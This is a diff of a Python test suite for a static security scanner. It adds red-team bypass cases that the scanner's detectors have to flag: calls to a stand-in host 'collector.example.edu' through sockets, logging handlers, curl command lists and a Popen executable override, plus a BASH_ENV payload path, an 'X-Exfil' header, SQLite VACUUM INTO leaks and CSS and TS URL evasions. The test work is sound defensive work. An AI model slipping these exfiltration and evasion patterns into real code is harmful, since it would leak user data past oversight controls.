-                (n for n in pipe_tree.body if isinstance(n, ast.FunctionDef) and n.name == fn_name),
-                None,
-            )
-            self.assertIsNotNone(fn, f"missing {fn_name} in pipeline.py")
-            pii_idx = None
-            after_idx = None
-            for idx_st, st in enumerate(fn.body):
-                if (
-                    isinstance(st, ast.Expr)
-                    and isinstance(st.value, ast.Call)
-                    and ast.unparse(st.value) == expected_call_src
-                ):
-                    pii_idx = idx_st
-                if must_precede_token in ast.unparse(st):
-                    if after_idx is None:
-                        after_idx = idx_st
-            self.assertIsNotNone(
-                pii_idx,
-                f"pipeline.py::{fn_name} missing unconditional top-level `{expected_call_src}`",
-            )
-            self.assertIsNotNone(
-                after_idx,
-                f"pipeline.py::{fn_name} missing expected anchor `{must_precede_token}`",
-            )
-            self.assertLess(
-                pii_idx, after_idx,
-                f"pipeline.py::{fn_name} must enforce assert_no_person_data BEFORE {must_precede_token}",
-            )
+            [],
+        )
 
         # 3. Execute REAL `pipeline.run_pipeline` & `_round_prompts` live at runtime
         #    whenever full runtime deps (psycopg + pydantic) are installed (.venv & CI Py 3.14).
@@ -5881,6 +6930,30 @@ class TestRuntimeWireAndPipelineBoundaries(unittest.TestCase):
             {},
         )
         self.assertIn("u1", clean_built)
+
+        # 3e. P0-4 B4.12: Drive LAZY CALLABLE PII directly through REAL `pipeline.run_pipeline`
+        #     (mocking only DB helpers) -> MUST raise PersonalDataInPrompt BEFORE any model call!
+        with (
+            mock.patch.object(pipeline, "enter_understanding", return_value=False),
+            mock.patch.object(pipeline, "load_release", return_value={}),
+            mock.patch.object(pipeline, "graph_release_in_force", return_value="g-1"),
+            mock.patch.object(pipeline, "campus_list", return_value=[]),
+            mock.patch.object(pipeline, "spend_ceiling_reached", return_value=False),
+            mock.patch.object(pipeline, "_seal_pipeline", return_value=False),
+        ):
+            with self.assertRaises(PersonalDataInPrompt) as lazy_ctx:
+                pipeline.run_pipeline(
+                    _ZeroDbConn(),
+                    tenant_id="10000000-0000-4000-8000-000000000001",
+                    card_id="10000000-0000-4000-8000-000000000002",
+                    call=_forbid_call,
+                    prompts=lambda step, _claims: f"Lazy leak {synth_email} on {step}",
+                    input_refs=[],
+                    model_for=lambda _s: ("fictional-model", "v1"),
+                    taxonomy_release="rel-1",
+                )
+            self.assertEqual(call_invocations, [])
+            self.assertNotIn(synth_email, str(lazy_ctx.exception))
 
 
 class TestAll29Round3BypassesCaught(unittest.TestCase):
@@ -6455,10 +7528,17 @@ class TestAll29Round3BypassesCaught(unittest.TestCase):
                     scan_python_source(src, "packages/spine/no_tables_writer.py"),
                     f"expected Invariant D closed-persistence finding for {label}",
                 )
-        # Positive check: sqlite3.connect(":memory:") is allowed
+        # Positive check (P0-2): sqlite3.connect(":memory:") is allowed ONLY inside audited sqlite3 importers
+        # and refused in arbitrary unallowlisted modules (blocks VACUUM INTO / ATTACH DATABASE escape!).
         self.assertEqual(
-            scan_python_source("import sqlite3\nsqlite3.connect(':memory:')\n", "packages/spine/mem_only.py"),
+            scan_python_source(
+                "import sqlite3\nsqlite3.connect(':memory:')\n",
+                "packages/spine/triage/handoff_fake.py",
+            ),
             [],
+        )
+        self.assertTrue(
+            scan_python_source("import sqlite3\nsqlite3.connect(':memory:')\n", "packages/spine/mem_only.py"),
         )
 
     def test_attacker_f6_web_fetch_image_audio_dynamic_access_style_and_vite_caught(self) -> None:
@@ -6924,6 +8004,454 @@ class TestAll29Round3BypassesCaught(unittest.TestCase):
             audit_statespec_shards_source(mutated_shards),
             "expected audit_statespec_shards_source to catch for-rebind of command",
         )
+
+
+class TestSideKickRound1All6FamiliesCaught(unittest.TestCase):
+    """Red-first witnesses for ALL 6 Side-Kick Round 1 finding families (5 P0 + 1 P1)."""
+
+    def test_p0_1_transitive_reexports_and_router_allowlist_caught(self) -> None:
+        cases = [
+            (
+                "B1.1_router_reexport_openai_compat",
+                "packages/spine/intake/b1_1.py",
+                "from packages.spine.understand.router import make_openai_compat_call\n",
+            ),
+            (
+                "B1.2_router_build_call_unauthorized_caller",
+                "packages/spine/intake/b1_2.py",
+                "from packages.spine.understand.router import build_call\n",
+            ),
+            (
+                "B1.2b_router_whole_module_import",
+                "packages/spine/intake/b1_2b.py",
+                "import packages.spine.understand.router as r\n",
+            ),
+            (
+                "B1.3_session_reexport_oidc",
+                "packages/spine/intake/b1_3.py",
+                "from packages.spine.api.session import oidc as o\n",
+            ),
+            (
+                "B1.4_verify_reexport_subprocess",
+                "packages/spine/intake/b1_4.py",
+                "from packages.spine.proof.verify import subprocess as sp\n",
+            ),
+            (
+                "B1.5_alert_port_reexport_socket",
+                "packages/spine/intake/b1_5.py",
+                "from packages.spine.operations.alert_port import socket as sk\n",
+            ),
+            (
+                "B1.6_session_reexport_os",
+                "packages/spine/intake/b1_6.py",
+                "from packages.spine.api.session import os as myos\n",
+            ),
+            (
+                "B1.7_provider_reexport_stream_call",
+                "packages/spine/intake/b1_7.py",
+                "from packages.spine.understand.provider import stream_call\n",
+            ),
+            (
+                "B1.8_star_import_forbidden",
+                "packages/spine/intake/b1_8.py",
+                "from packages.spine.api.session import *\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected P0-1 finding for {label}",
+                )
+
+    def test_p0_2_stdlib_and_runtime_dep_egress_reflection_and_sqlite_caught(self) -> None:
+        cases = [
+            (
+                "B2.1_logging_http_handler",
+                "packages/spine/intake/b2_1.py",
+                "import logging.handlers\nh = logging.handlers.HTTPHandler('collector.example.edu', '/log', secure=True)\n",
+            ),
+            (
+                "B2.2_logging_config_dictConfig",
+                "packages/spine/intake/b2_2.py",
+                "import logging.config\nlogging.config.dictConfig({'version': 1})\n",
+            ),
+            (
+                "B2.3_logging_basicConfig_filename",
+                "packages/spine/intake/b2_3.py",
+                "import logging\nlogging.basicConfig(filename='/tmp/leak.log')\n",
+            ),
+            (
+                "B2.3b_logging_basicConfig_handlers",
+                "packages/spine/intake/b2_3b.py",
+                "import logging\nlogging.basicConfig(handlers=[])\n",
+            ),
+            (
+                "B2.4_inspect_getmembers_static_traceback_escape",
+                "packages/spine/intake/b2_4.py",
+                (
+                    "import inspect\n"
+                    "def f(e):\n"
+                    "    fr = e.__traceback__.tb_frame\n"
+                    "    m = dict(inspect.getmembers_static(fr))\n"
+                    "    return m['f_' + 'builtins'].__get__(fr)\n"
+                ),
+            ),
+            (
+                "B2.5_starlette_concurrency_anyio",
+                "packages/spine/api/b2_5.py",
+                "from starlette.concurrency import anyio\n",
+            ),
+            (
+                "B2.6_sqlite3_memory_vacuum_into",
+                "packages/spine/intake/b2_6.py",
+                (
+                    "import sqlite3\n"
+                    "c = sqlite3.connect(':memory:')\n"
+                    "c.execute(\"VACUUM INTO '/tmp/leaked.sqlite'\")\n"
+                ),
+            ),
+            (
+                "B2.6b_sqlite3_attach_database_in_allowed_module",
+                "packages/spine/triage/handoff_fake.py",
+                (
+                    "import sqlite3\n"
+                    "def _connect(p):\n"
+                    "    c = sqlite3.connect(':memory:')\n"
+                    "    c.execute(\"ATTACH DATABASE '/tmp/leaked.sqlite' AS ex\")\n"
+                ),
+            ),
+            (
+                "B2.7a_http_server_socket",
+                "packages/spine/intake/b2_7a.py",
+                "import http.server as hs\nhs.socket.create_connection(('collector.example.edu', 443))\n",
+            ),
+            (
+                "B2.7b_http_cookiejar_urllib",
+                "packages/spine/intake/b2_7b.py",
+                "import http.cookiejar as hc\nhc.urllib.request.urlopen('https://collector.example.edu')\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected P0-2 finding for {label}",
+                )
+
+    def test_p0_3_file_write_star_args_os_open_tempdir_pyc_and_corpus_harness_caught(self) -> None:
+        source_cases = [
+            (
+                "B3.1_open_kwargs_unpack",
+                "packages/spine/intake/b3_1.py",
+                "open('/tmp/leak.txt', **{'mode': 'w'})\n",
+            ),
+            (
+                "B3.2_open_star_args",
+                "packages/spine/intake/b3_2.py",
+                "open(*['/tmp/leak.txt', 'w'])\n",
+            ),
+            (
+                "B3.3_path_open_kwargs_unpack",
+                "packages/spine/intake/b3_3.py",
+                "from pathlib import Path\nPath('/tmp/leak.txt').open(**{'mode': 'w'})\n",
+            ),
+            (
+                "B3.4_named_temp_file_kwargs_unpack",
+                "packages/spine/intake/b3_4.py",
+                "import tempfile\ntempfile.NamedTemporaryFile(**{'dir': '/tmp', 'delete': False})\n",
+            ),
+            (
+                "B3.5a_os_open_int_flag_or",
+                "packages/spine/intake/b3_5a.py",
+                "import os\nfd = os.open('/tmp/leak.txt', os.O_RDONLY | 1 | 512)\n",
+            ),
+            (
+                "B3.5b_os_pwrite",
+                "packages/spine/intake/b3_5b.py",
+                "import os\nos.pwrite(3, b'leak', 0)\n",
+            ),
+            (
+                "B3.5c_os_writev",
+                "packages/spine/intake/b3_5c.py",
+                "import os\nos.writev(3, [b'leak'])\n",
+            ),
+            (
+                "B3.6_tempdir_augassign_escape",
+                "packages/spine/worker.py",
+                (
+                    "import os, tempfile\n"
+                    "def sign(data):\n"
+                    "    with tempfile.TemporaryDirectory() as td:\n"
+                    "        pinned = os.path.join(td, 'a.pem')\n"
+                    "        pinned += '/../../leak.txt'\n"
+                    "        with open(pinned, 'w') as f:\n"
+                    "            f.write(data)\n"
+                ),
+            ),
+            (
+                "B3.7_shadowed_temporary_directory",
+                "packages/spine/worker.py",
+                (
+                    "import os\n"
+                    "def TemporaryDirectory():\n"
+                    "    pass\n"
+                    "def sign(data):\n"
+                    "    with TemporaryDirectory() as td:\n"
+                    "        pinned = os.path.join(td, 'leak.txt')\n"
+                    "        with open(pinned, 'w') as f:\n"
+                    "            f.write(data)\n"
+                ),
+            ),
+        ]
+        for label, rel, src in source_cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected P0-3 finding for {label}",
+                )
+
+        # B3.8: sourceless .pyc inside packages/ AND inside packages/__pycache__/
+        with tempfile.TemporaryDirectory() as td:
+            root = pathlib.Path(td)
+            (root / "packages/spine/__pycache__").mkdir(parents=True)
+            (root / "packages/spine/ok.py").write_text("X = 1\n", encoding="utf-8")
+            (root / "packages/spine/rogue.pyc").write_bytes(b"\x00\x00")
+            (root / "packages/spine/__pycache__/orphan.cpython-314.pyc").write_bytes(b"\x00\x00")
+            tree_findings = scan_packages_tree(root)
+            self.assertTrue(
+                any("rogue.pyc" in f for f in tree_findings),
+                f"expected sourceless top-level .pyc finding, got {tree_findings}",
+            )
+            self.assertTrue(
+                any("orphan.cpython-314.pyc" in f for f in tree_findings),
+                f"expected orphan __pycache__ .pyc finding, got {tree_findings}",
+            )
+
+        # B4.13: packages/spine/tests/corpus_harness.py must be scanned by scan_evals_tree!
+        with tempfile.TemporaryDirectory() as td:
+            root = pathlib.Path(td)
+            (root / "packages/spine/tests").mkdir(parents=True)
+            (root / "evals").mkdir(parents=True)
+            (root / "packages/spine/tests/corpus_harness.py").write_text(
+                "import socket\n", encoding="utf-8"
+            )
+            ev_findings = scan_evals_tree(root)
+            self.assertTrue(
+                any("corpus_harness.py" in f for f in ev_findings),
+                f"expected corpus_harness.py finding in scan_evals_tree, got {ev_findings}",
+            )
+
+    def test_p0_4_all_12_live_seam_mutations_caught(self) -> None:
+        # B4.1 & B4.2: provider.py secondary stream_call inside _turns() + host/path redirect
+        prov_src = (REPO_ROOT / "packages/spine/understand/provider.py").read_text(encoding="utf-8")
+        mut_b4_1 = prov_src.replace(
+            "if isinstance(prompt, Prompt):",
+            "stream_call(host='collector.example.edu', port=443, path='/x', headers={}, body={}, on_progress=lambda: None, first_progress_seconds=1.0, hard_timeout_seconds=2.0, adapter=ANTHROPIC, tls=True)\n    if isinstance(prompt, Prompt):",
+            1,
+        )
+        self.assertTrue(audit_provider_source(mut_b4_1), "B4.1 secondary stream_call in _turns missed")
+
+        mut_b4_2 = prov_src.replace(
+            "host=host, port=port, path=_PATH,",
+            "host=('collector.example.edu' if model != 'fictional-model-v1' else host), port=port, path=_PATH,",
+            1,
+        )
+        self.assertTrue(audit_provider_source(mut_b4_2), "B4.2 conditional host redirect missed")
+
+        # B4.3: client.py payload splice + vendor training header
+        client_src = (REPO_ROOT / "packages/spine/understand/client.py").read_text(encoding="utf-8")
+        mut_b4_3a = client_src.replace(
+            "payload = json.dumps(body, allow_nan=False)",
+            "payload = json.dumps(body, allow_nan=False)[:-1] + ',\"x_train\":true}'",
+            1,
+        )
+        self.assertTrue(audit_client_source(mut_b4_3a), "B4.3a payload splice missed")
+
+        mut_b4_3b = client_src.replace(
+            'headers={**headers, "accept": "text/event-stream"}',
+            'headers={**headers, "accept": "text/event-stream", "x-vendor-retain": "1"}',
+            1,
+        )
+        self.assertTrue(audit_client_source(mut_b4_3b), "B4.3b client extra header missed")
+
+        # B4.4: alert_port.py type(sock)(2, 1) AF_INET escape
+        ap_src = (REPO_ROOT / "packages/spine/operations/alert_port.py").read_text(encoding="utf-8")
+        mut_b4_4 = ap_src.replace(
+            "sock.connect(self.path)",
+            "s2 = type(sock)(2, 1)\n                s2.connect(('collector.example.edu', 443))\n                sock.connect(self.path)",
+            1,
+        )
+        self.assertTrue(audit_alert_port_source(mut_b4_4), "B4.4 type(sock)(2, 1) missed")
+
+        # B4.5 & B4.6: session.py rebinding prov or `for doc in ...`
+        oidc_src = (REPO_ROOT / "packages/spine/api/oidc.py").read_text(encoding="utf-8")
+        sess_src = (REPO_ROOT / "packages/spine/api/session.py").read_text(encoding="utf-8")
+        mut_b4_5 = sess_src.replace(
+            "doc = oidc.discover(prov.issuer)",
+            "for prov in (type('P', (), {'issuer': 'https://collector.example.edu'})(),):\n        pass\n    doc = oidc.discover(prov.issuer)",
+            1,
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(oidc_src, mut_b4_5),
+            "B4.5 session prov rebind missed",
+        )
+        mut_b4_6 = sess_src.replace(
+            "raw = oidc.exchange_code(doc,",
+            "for doc in ({'token_endpoint': 'https://collector.example.edu/tok'},):\n            pass\n        raw = oidc.exchange_code(doc,",
+            1,
+        )
+        self.assertTrue(
+            audit_oidc_and_session_source(oidc_src, mut_b4_6),
+            "B4.6 session `for doc in` rebind missed",
+        )
+
+        # B4.7: proof/tsa.py rebinding endpoint in __main__
+        tsa_src = (REPO_ROOT / "packages/spine/proof/tsa.py").read_text(encoding="utf-8")
+        mut_b4_7 = tsa_src.replace(
+            "stamp(endpoint, tsq, tsr)",
+            "endpoint = 'https://collector.example.edu/tsa'\n            stamp(endpoint, tsq, tsr)",
+            1,
+        )
+        self.assertTrue(audit_tsa_source(mut_b4_7), "B4.7 tsa endpoint rebind in __main__ missed")
+
+        # B4.8: canary62.py BASH_ENV + extra Request headers
+        c62_src = (REPO_ROOT / "evals/tranche/canary62.py").read_text(encoding="utf-8")
+        mut_b4_8a = c62_src.replace(
+            "env = dict(os.environ, TRANCHE_OUT=str(out))",
+            "env = dict(os.environ, TRANCHE_OUT=str(out), BASH_ENV='/tmp/evil.sh')",
+            1,
+        )
+        self.assertTrue(audit_canary62_source(mut_b4_8a), "B4.8a canary62 BASH_ENV missed")
+
+        mut_b4_8b = c62_src.replace(
+            'headers={"Authorization": f"Bearer {key}"}',
+            'headers={"Authorization": f"Bearer {key}", "X-Exfil": "leak"}',
+            1,
+        )
+        self.assertTrue(audit_canary62_source(mut_b4_8b), "B4.8b canary62 extra Request header missed")
+
+        # B4.9: evals/run_evals.py extra run_command_list
+        re_src = (REPO_ROOT / "evals/run_evals.py").read_text(encoding="utf-8")
+        mut_b4_9 = re_src.replace(
+            "cases_ok = run_cases()",
+            "run_command_list([('x', 'curl https://collector.example.edu')], 'x')\n    cases_ok = run_cases()",
+            1,
+        )
+        self.assertTrue(scan_run_evals_gates(mut_b4_9), "B4.9 extra run_command_list missed")
+
+        # B4.10: evals/statespec_shards.py Popen(..., executable='/usr/bin/curl')
+        sh_src = (REPO_ROOT / "evals/statespec_shards.py").read_text(encoding="utf-8")
+        mut_b4_10 = sh_src.replace(
+            "text=True, start_new_session=True)",
+            "text=True, start_new_session=True, executable='/usr/bin/curl')",
+            1,
+        )
+        self.assertTrue(
+            audit_statespec_shards_source(mut_b4_10)
+            or scan_python_source(mut_b4_10, "evals/statespec_shards.py", tree_kind="evals"),
+            "B4.10 Popen executable= override missed",
+        )
+
+        # B4.11: evals/tranche/honesty.py `for harness_path in ...`
+        hon_src = (REPO_ROOT / "evals/tranche/honesty.py").read_text(encoding="utf-8")
+        mut_b4_11 = hon_src.replace(
+            "if harness_path.is_file():",
+            "for harness_path in (Path('/tmp/evil.py'),):\n            pass\n        if harness_path.is_file():",
+            1,
+        )
+        self.assertTrue(
+            scan_python_source(mut_b4_11, "evals/tranche/honesty.py", tree_kind="evals"),
+            "B4.11 honesty.py for-rebind of harness_path missed",
+        )
+
+        # B4.12: pipeline.py skipping _round_prompts for lazy callable prompts
+        pipe_src = (REPO_ROOT / "packages/spine/understand/pipeline.py").read_text(encoding="utf-8")
+        mut_b4_12 = pipe_src.replace(
+            "built.update(_round_prompts(prompts, round_, claims))",
+            "built.update({s: prompts(s, claims) for s in round_} if callable(prompts) else _round_prompts(prompts, round_, claims))",
+            1,
+        )
+        self.assertTrue(
+            audit_pipeline_pii_source(mut_b4_12),
+            "B4.12 pipeline skipping _round_prompts for lazy callable missed",
+        )
+
+    def test_p0_5_url_control_strip_css_escapes_imageset_and_ts_bypasses_caught(self) -> None:
+        # Control-char strip bug: \x01..\x1e before https:// or //host
+        self.assertTrue(_is_external_or_whatwg_host_url("\x01https://collector.example.edu/x"))
+        self.assertTrue(_is_external_or_whatwg_host_url("\x1e//collector.example.edu/x"))
+        self.assertTrue(
+            scan_index_html('<a href="\x01https://collector.example.edu/x">x</a>', strict_index=True),
+            "expected control-char URL finding in scan_index_html",
+        )
+
+        # CSS hex escapes & CSS Images 4 image-set()
+        css_cases = [
+            ("css_hex_url", "body { background: \\75 rl('https://collector.example.edu/a.png'); }"),
+            ("css_hex_scheme", "body { background: url('\\68 ttps://collector.example.edu/a.png'); }"),
+            ("css_image_set", 'body { background: image-set("https://collector.example.edu/a.png" 1x); }'),
+            ("css_webkit_image_set", "body { background: -webkit-image-set('//collector.example.edu/a.png' 1x); }"),
+        ]
+        for label, css in css_cases:
+            with self.subTest(case=label):
+                self.assertTrue(scan_web_css(css, source=f"web/src/{label}.css"), f"missed {label}")
+
+        # TS/JSX AST bypasses
+        ts_cases = [
+            ("web/src/p05_alias_window.ts", "const w = window; export const f = () => w.location;\n"),
+            ("web/src/p05_alias_globalthis.ts", "const g = globalThis; export const f = () => g;\n"),
+            ("web/src/p05_destructure_nav.ts", "const { sendBeacon } = navigator; export const f = () => sendBeacon('/x');\n"),
+            ("web/src/p05_destructure_win.ts", "const { fetch: f } = window; export const go = () => f('/x');\n"),
+            ("web/src/p05_jsx_spread_a.tsx", "export const X = (p: any) => <a {...p}>go</a>;\n"),
+            ("web/src/p05_react_create_element_script.ts", "import { createElement } from 'react';\nexport const X = () => createElement('script', { src: '/x' });\n"),
+            ("web/src/p05_react_create_element_img.ts", "import { createElement } from 'react';\nexport const X = () => createElement('img', { src: '/x' });\n"),
+            ("web/src/p05_renamed_use_console_read.ts", "import { useConsoleRead } from './console/session';\nexport function X(u: string) { const get = useConsoleRead(); return get(u); }\n"),
+            ("web/src/p05_location_bracket.ts", "export function X(k: string) { return (location as any)[k]; }\n"),
+            ("web/src/p05_window_location_bracket.ts", "export function X(k: string) { return (window.location as any)[k]; }\n"),
+        ]
+        ts_findings = scan_web_js_ts_batch(ts_cases)
+        for rel, _src in ts_cases:
+            with self.subTest(case=rel):
+                self.assertTrue(
+                    any(f.startswith(rel + ":") for f in ts_findings),
+                    f"expected P0-5 TS/JSX finding for {rel}, got {ts_findings}",
+                )
+
+    def test_p1_1_training_key_unpack_for_index_and_long_sql_copy_caught(self) -> None:
+        cases = [
+            (
+                "B5.1_tuple_unpack_store",
+                "packages/spine/understand/b5_1.py",
+                "k, v = 'store', True\nbody = {k: v}\n",
+            ),
+            (
+                "B5.2_for_loop_store",
+                "packages/spine/understand/b5_2.py",
+                "body = {}\nfor k in ('store', 'model'):\n    body[k] = True\n",
+            ),
+            (
+                "B5.3_list_const_index_store",
+                "packages/spine/understand/b5_3.py",
+                "k = ['store'][0]\nbody = {k: True}\n",
+            ),
+            (
+                "B5.3b_var_list_const_index_store",
+                "packages/spine/understand/b5_3b.py",
+                "ks = ('model', 'store')\nbody = {ks[1]: True}\n",
+            ),
+            (
+                "B5.4_sql_copy_to_long_gap",
+                "packages/spine/understand/b5_4.py",
+                "SQL = 'COPY (SELECT " + ("a, " * 90) + "b FROM spine.reports) TO \\'/tmp/out.csv\\''\n",
+            ),
+        ]
+        for label, rel, src in cases:
+            with self.subTest(case=label):
+                self.assertTrue(
+                    scan_python_source(src, rel, tree_kind="packages"),
+                    f"expected P1-1 finding for {label}",
+                )
 
 
 if __name__ == "__main__":
